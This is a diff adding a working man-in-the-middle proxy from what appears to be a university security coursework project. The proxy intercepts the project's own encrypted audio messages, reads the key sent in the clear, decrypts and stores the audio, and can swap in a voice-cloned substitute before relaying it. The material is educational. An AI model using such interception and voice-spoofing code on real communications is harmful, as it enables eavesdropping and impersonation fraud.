@@ -1,0 +1,235 @@
+"""
+mitm/mitm_proxy.py
+==================
+
+CS401 security coursework -- Man-in-the-Middle demonstration module.
+
+PURPOSE (educational / defensive): This module demonstrates, on an isolated lab
+network the students own and with a consenting participant, WHY transmitting an
+encryption key in the clear is unsafe. It is the "Cryptanalysis (MITM)" part of
+the course rubric (passive + active). The intended takeaway is a defensive one:
+confidentiality alone is not enough -- messages also need sender authentication
+(digital signatures / identity keys), which is written up as the project's
+"future work".
+
+Context in the demo: after the attacker machine is placed on the path between the
+two peers (ARP spoofing + an iptables redirect, see attack_setup.sh), the
+sender's connection lands on this proxy instead of the receiver. This proxy:
+
+  1. reads the incoming message and reads the AES key from the header
+     (the key is transmitted in the clear -- the weakness being demonstrated);
+  2. decrypts the audio                          -> passive observation;
+  3. optionally substitutes a different audio clip, re-encrypting with the same
+     key                                          -> active modification;
+  4. relays the message to the real receiver.
+
+The audio-substitution step is injected as a `transform` callable, so the engine
+can be exercised on a normal laptop with a trivial stub, and the Ubuntu GPU box
+can plug in the voice-synthesis module (voice_clone.py) without changing this
+file.
+"""
+
+import argparse
+import os
+import socket
+import sys
+import threading
+import time
+from dataclasses import dataclass
+
+# Allow this script to import the project's root modules however it is launched.
+sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
+
+import crypto_core  # noqa: E402
+import protocol     # noqa: E402
+
+
+@dataclass
+class Intercept:
+    """Record of one captured message, kept for logging and tests."""
+    key: bytes
+    real_audio: bytes
+    forwarded_audio: bytes   # equals real_audio in passive mode
+    sender_ip: str
+    timestamp: float
+
+
+class MitmProxy:
+    """A relaying TCP proxy that observes (passive) or substitutes (active) the
+    audio before forwarding it to the real receiver."""
+
+    def __init__(
+        self,
+        listen_port: int,
+        target_host: str,
+        target_port: int,
+        mode: str = "passive",          # "passive" or "active"
+        transform=None,                 # callable(real_audio) -> substitute_audio
+        loot_dir: str = "captures",
+        listen_host: str = "0.0.0.0",
+    ):
+        assert mode in ("passive", "active")
+        self.listen_host = listen_host
+        self.listen_port = listen_port
+        self.target_host = target_host
+        self.target_port = target_port
+        self.mode = mode
+        self.transform = transform
+        self.loot_dir = loot_dir
+
+        self._intercepts: list[Intercept] = []
+        self._lock = threading.Lock()
+        self._server_sock: socket.socket | None = None
+        self._thread: threading.Thread | None = None
+        self._running = False
+
+        os.makedirs(self.loot_dir, exist_ok=True)
+
+    # -- lifecycle ---------------------------------------------------------
+    def start(self) -> None:
+        self._server_sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        self._server_sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+        self._server_sock.bind((self.listen_host, self.listen_port))
+        self.listen_port = self._server_sock.getsockname()[1]
+        self._server_sock.listen(5)
+        self._running = True
+        self._thread = threading.Thread(target=self._accept_loop, daemon=True)
+        self._thread.start()
+        print(f"[proxy] listening on {self.listen_host}:{self.listen_port}, "
+              f"relaying to {self.target_host}:{self.target_port} "
+              f"[mode={self.mode}]")
+
+    def stop(self) -> None:
+        self._running = False
+        if self._server_sock:
+            self._server_sock.close()
+
+    def get_intercepts(self) -> list[Intercept]:
+        with self._lock:
+            return list(self._intercepts)
+
+    # -- relay logic -------------------------------------------------------
+    def _accept_loop(self) -> None:
+        while self._running:
+            try:
+                conn, addr = self._server_sock.accept()
+            except OSError:
+                break
+            try:
+                self._handle(conn, addr)
+            except Exception as exc:
+                print(f"[proxy] error handling {addr}: {exc}")
+            finally:
+                conn.close()
+
+    def _handle(self, conn: socket.socket, addr) -> None:
+        # (1) read the message; the key is in the clear in the header
+        key, nonce, ciphertext, tag = protocol.read_message(conn)
+        print(f"\n[proxy] captured a message from {addr[0]}")
+        print(f"[proxy] key read from header: {key.hex()}")
+
+        # (2) decrypt -- passive observation
+        real_audio = crypto_core.decrypt(key, nonce, ciphertext, tag)
+        print(f"[proxy] decrypted {len(real_audio):,} bytes")
+        real_path = self._save(real_audio, prefix="real")
+        print(f"[proxy] saved observed audio -> {real_path}")
+
+        # (3) choose what to relay
+        if self.mode == "passive":
+            forwarded_audio = real_audio
+            out_wire = protocol.pack(key, nonce, ciphertext, tag)  # unchanged
+            print("[proxy] passive: relaying the original message unchanged")
+        else:  # active
+            substitute = self.transform(real_audio) if self.transform else real_audio
+            forwarded_audio = substitute
+            sub_path = self._save(substitute, prefix="substitute")
+            print(f"[proxy] active: substituted audio -> {sub_path}")
+            # re-encrypt the substitute with the same key (fresh nonce)
+            n2, ct2, tag2 = crypto_core.encrypt(substitute, key)
+            out_wire = protocol.pack(key, n2, ct2, tag2)
+            print("[proxy] re-encrypted substitute with the same key")
+
+        # (4) relay to the real receiver
+        try:
+            with socket.create_connection((self.target_host, self.target_port),
+                                          timeout=10) as fwd:
+                fwd.sendall(out_wire)
+            print(f"[proxy] relayed to {self.target_host}:{self.target_port}")
+        except Exception as exc:
+            print(f"[proxy] could not relay to receiver: {exc}")
+
+        with self._lock:
+            self._intercepts.append(
+                Intercept(key, real_audio, forwarded_audio, addr[0], time.time())
+            )
+
+    def _save(self, audio: bytes, prefix: str) -> str:
+        name = f"{prefix}_{int(time.time() * 1000)}.wav"
+        path = os.path.join(self.loot_dir, name)
+        with open(path, "wb") as f:
+            f.write(audio)
+        return path
+
+
+# ---------------------------------------------------------------------------
+# Command line entry point (used on the Ubuntu lab machine).
+#   passive:  python mitm/mitm_proxy.py --target-host <receiver-ip> --mode passive
+#   active:   python mitm/mitm_proxy.py --target-host <receiver-ip> --mode active \
+#                    --fake-text "the message to synthesise in the sender's voice"
+# In active mode it lazily imports voice_clone (XTTS) and uses the observed audio
+# as the reference voice. That import only works on the GPU box with torch/XTTS,
+# which is why it is deferred to here and not at the top of the file.
+# ---------------------------------------------------------------------------
+def _build_active_transform(fake_text: str):
+    import voice_clone  # lazy: only needed/available on the Ubuntu GPU machine
+
+    def transform(real_audio: bytes) -> bytes:
+        # use the observed audio as the reference voice, synthesise `fake_text`
+        return voice_clone.synthesize(reference_wav=real_audio, text=fake_text)
+
+    return transform
+
+
+def main() -> None:
+    parser = argparse.ArgumentParser(description="CS401 MITM demonstration proxy")
+    parser.add_argument("--listen-host", default="0.0.0.0")
+    parser.add_argument("--listen-port", type=int, default=protocol_default_port())
+    parser.add_argument("--target-host", required=True, help="the real receiver's IP")
+    parser.add_argument("--target-port", type=int, default=protocol_default_port())
+    parser.add_argument("--mode", choices=["passive", "active"], default="passive")
+    parser.add_argument("--fake-text", default="",
+                        help="active mode: text to synthesise in the sender's voice")
+    parser.add_argument("--loot-dir", default="captures")
+    args = parser.parse_args()
+
+    transform = None
+    if args.mode == "active":
+        if not args.fake_text:
+            parser.error("--fake-text is required in active mode")
+        transform = _build_active_transform(args.fake_text)
+
+    proxy = MitmProxy(
+        listen_port=args.listen_port,
+        target_host=args.target_host,
+        target_port=args.target_port,
+        mode=args.mode,
+        transform=transform,
+        loot_dir=args.loot_dir,
+    )
+    proxy.start()
+    print("[proxy] running; press Ctrl+C to stop")
+    try:
+        while True:
+            time.sleep(1)
+    except KeyboardInterrupt:
+        proxy.stop()
+        print("\n[proxy] stopped")
+
+
+def protocol_default_port() -> int:
+    import netcore
+    return netcore.DEFAULT_PORT
+
+
+if __name__ == "__main__":
+    main()
